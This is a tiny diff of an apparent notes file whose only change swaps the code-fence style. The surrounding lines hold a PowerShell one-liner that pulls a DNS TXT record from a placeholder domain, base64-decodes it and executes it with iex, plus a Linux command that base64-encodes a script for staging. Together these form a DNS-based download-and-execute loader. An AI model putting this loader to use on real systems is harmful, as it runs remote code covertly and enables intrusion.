@@ -1,7 +1,7 @@
 # Powershell
-'''
+```
 $m=(-join (resolve-dnsname -type txt txt.domain.here).strings); iex (([System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($m))))
-'''
+```
 
 # base64 encode on linux
 cat test.ps1 | base64 -w 0
